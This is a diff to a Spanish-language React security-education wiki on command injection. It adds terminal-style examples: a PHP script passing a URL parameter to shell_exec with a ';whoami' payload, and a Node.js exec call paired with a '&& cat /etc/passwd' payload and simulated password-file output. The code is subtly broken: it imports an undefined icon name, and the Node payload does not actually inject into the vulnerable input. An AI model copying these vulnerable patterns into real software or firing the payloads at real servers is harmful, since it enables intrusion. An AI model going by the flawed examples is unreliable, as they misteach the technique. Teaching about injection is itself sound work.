@@ -2,7 +2,7 @@ import React, { useState, useMemo } from 'react';
 import { 
   Terminal, Shield, Zap, Skull, 
   Lock, BookOpen, Search, ChevronRight, 
-  Cpu, Bug, X, Eye, Server, AlertTriangle
+  Cpu, Bug, X, Eye, Server, AlertTriangle, code
 } from 'lucide-react';
 
 export default function App() {
@@ -25,6 +25,48 @@ export default function App() {
     >
       {label}
     </button>
+  );
+// ==========================================
+  // COMPONENTE DE EJEMPLO GRAFICO (TERMINAL)
+  // ==========================================
+  const ExampleBlock = ({ title, code, payload, output }) => (
+    <div className="bg-slate-900 border border-slate-800 rounded-2xl overflow-hidden my-8 shadow-2xl">
+      <div className="bg-slate-800 px-6 py-3 border-b border-slate-700 flex justify-between items-center relative">
+        <span className="text-xs font-mono text-purple-400 uppercase tracking-widest">{title}</span>
+        <div className="flex gap-1.5">
+          <div className="w-2.5 h-2.5 rounded-full bg-red-500 animate-pulse"></div>
+          <div className="w-2.5 h-2.5 rounded-full bg-yellow-500"></div>
+          <div className="w-2.5 h-2.5 rounded-full bg-green-500"></div>
+        </div>
+        <div className="absolute inset-x-0 bottom-0 h-1 bg-purple-500 shadow-[0_0_10px_purple]"></div>
+      </div>
+      
+      <div className="p-6 space-y-4">
+        {/* BLOQUE DE CODIGO */}
+        <div>
+          <span className="text-[10px] text-slate-500 uppercase tracking-widest">Código Fuente Vulnerable</span>
+          <pre className="p-4 text-xs font-mono text-slate-300 bg-slate-950 rounded-lg overflow-x-auto mt-2 border border-purple-900/30">
+            <code>{code}</code>
+          </pre>
+        </div>
+
+        {/* INYECCION (PAYLOAD) */}
+        <div>
+          <span className="text-[10px] text-slate-500 uppercase tracking-widest">Input del Atacante (Inyección)</span>
+          <div className="p-4 bg-slate-950 text-red-500 font-mono text-xs rounded-lg mt-2 flex items-center gap-3 border border-red-900/40">
+            <Skull size={14} className="text-red-600"/> {payload}
+          </div>
+        </div>
+
+        {/* SALIDA DE TERMINAL */}
+        <div>
+          <span className="text-[10px] text-slate-500 uppercase tracking-widest">Salida del Servidor (Terminal)</span>
+          <div className="p-4 bg-slate-950 text-green-500 font-mono text-xs rounded-lg mt-2 border border-green-900/30">
+            {output}
+          </div>
+        </div>
+      </div>
+    </div>
   );
 
   // ==========================================
@@ -60,47 +102,50 @@ export default function App() {
         </div>
       )
     },
-    anatomia: {
-      title: "Anatomía del Código Vulnerable",
-      icon: Bug,
-      tags: ["código", "desarrollo", "php", "nodejs", "vulnerabilidad"],
+   anatomia: {
+      title: "Anatomía Insegura (Ejemplos)",
+      icon: Code,
+      tags: ["código", "ejemplos-visuales", "php", "nodejs", "shell_exec"],
       content: (
         <div className="space-y-6 text-slate-300 font-sans text-base leading-relaxed">
           <p>
-            Para comprender cómo se traduce la teoría en un entorno de producción, es imperativo examinar la estructura interna del software inseguro. La vulnerabilidad se manifiesta con mayor frecuencia en lenguajes interpretados de tipado dinámico, donde las abstracciones de alto nivel facilitan la concatenación directa de cadenas de texto.
+            Para consolidar la comprensión técnica, es imperativo visualizar cómo se ve el código fuente vulnerable y la ejecución de la inyección en tiempo real. Esta sección es una consola interactiva que simula entornos inseguros y la respuesta del servidor host.
           </p>
 
-          <h4 className="text-red-400 font-mono font-bold text-sm uppercase tracking-wider mt-4">&gt;_ Caso de Estudio: Concatenación Imperdonable en PHP</h4>
-          <p className="text-sm">
-            Consideremos una utilidad administrativa diseñada para que el personal técnico verifique la conectividad de los servidores perimetrales desde un panel web interno:
-          </p>
-
-          <div className="rounded-lg overflow-hidden border border-purple-900/40 bg-slate-950 my-4">
-            <div className="bg-slate-900 px-4 py-2 border-b border-purple-900/20 flex justify-between items-center">
-              <span className="text-xs font-mono text-red-400 uppercase tracking-widest">🚨 SCRIPT VULNERABLE: ping.php</span>
-            </div>
-            <pre className="p-4 text-xs font-mono text-slate-300 overflow-x-auto">
-<code>{`<?php
-  // 1. Recepción directa del parámetro HTTP sin ningún filtro sintáctico
-  $ip_address = $_GET['target_host'];
+          <ExampleBlock 
+            title="Ejemplo 1: PHP shell_exec (Red Team)"
+            code={`<?php
+  // Se recibe la IP desde la URL (?ip=127.0.0.1)
+  $target_ip = $_GET['ip'];
   
-  // 2. CONCATENACIÓN DE CONTROL Y DATOS: El shell ejecutará el string completo
-  // Vulnerabilidad crítica provocada por la envoltura 'shell_exec'
-  $output = shell_exec("ping -c 3 " . $ip_address);
-  
-  // 3. Renderizado de la salida del sistema operativo en el navegador
-  echo "<pre>" . $output . "</pre>";
-?>`}</code>
-            </pre>
-          </div>
+  // VULNERABILIDAD: Concatenación directa al shell de Linux
+  echo shell_exec("ping -c 4 " . $target_ip);
+?>`}
+            payload="curl http://vulnerable-site.app/ping.php?ip=127.0.0.1;whoami"
+            output="PING 127.0.0.1 (127.0.0.1) 56(84) bytes of data.
+64 bytes from 127.0.0.1: icmp_seq=1 ttl=64 time=0.040 ms
+...
+uid=33(www-data) gid=33(www-data) groups=33(www-data)"
+          />
 
-          <h4 className="text-white font-mono font-bold text-base mt-6">Análisis del Flujo de Ejecución</h4>
-          <p className="text-sm">
-            Si el input recibido es un dato legítimo como <code className="text-purple-400">192.168.1.50</code>, el comando final que procesa el sistema operativo es <code className="text-slate-400">ping -c 3 192.168.1.50</code>, devolviendo métricas normales. Sin embargo, al carecer de una <WikiLink to="prevencion" label="Estrategia de Defensa" />, si un operador malicioso altera el flujo insertando delimitadores lógicos de consola, el sistema operativo interpretará las sentencias de forma secuencial aislada, rompiendo la sandbox de la aplicación web.
-          </p>
+          <ExampleBlock 
+            title="Ejemplo 2: Node.js child_process.exec (Red Team)"
+            code={`const { exec } = require('child_process');
+const userInput = '...'; // Recibido desde formulario web
+
+// Invocación del shell BASH en Linux
+exec(\`ls \${userInput}\`, (error, stdout, stderr) => {
+    console.log(stdout);
+});`}
+            payload="node vulnerable-script.js && cat /etc/passwd"
+            output="file1.txt file2.txt file3.js
+root:x:0:0:root:/root:/bin/bash
+daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
+..."
+          />
         </div>
       )
-    },
+    }, 
     vectores: {
       title: "Vectores de Ataque & Red Team",
       icon: Search,
